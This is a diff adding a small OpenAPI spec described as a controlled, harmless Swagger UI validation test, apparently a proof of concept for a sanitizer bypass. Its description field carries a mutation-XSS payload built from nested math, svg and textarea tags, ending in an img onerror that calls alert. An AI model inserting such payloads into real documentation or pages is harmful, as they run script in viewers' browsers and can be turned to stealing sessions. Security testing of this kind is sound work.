@@ -1,0 +1,18 @@
+openapi: 3.0.3
+info:
+  title: UFABC Next - controlled Swagger UI test
+  version: 1.0.0
+  description: |
+    This is a harmless validation document. If script execution occurs, it only
+    shows the current page origin in an alert. It sends no data anywhere.
+
+    <math><mtext><option><FAKEFAKE><option></option><mglyph><svg><mtext><textarea><a title="</textarea><img src='#' onerror='alert(location.origin)'>">
+servers:
+  - url: https://example.invalid
+paths:
+  /validation-only:
+    get:
+      summary: Display-only validation operation
+      responses:
+        '200':
+          description: Display-only response
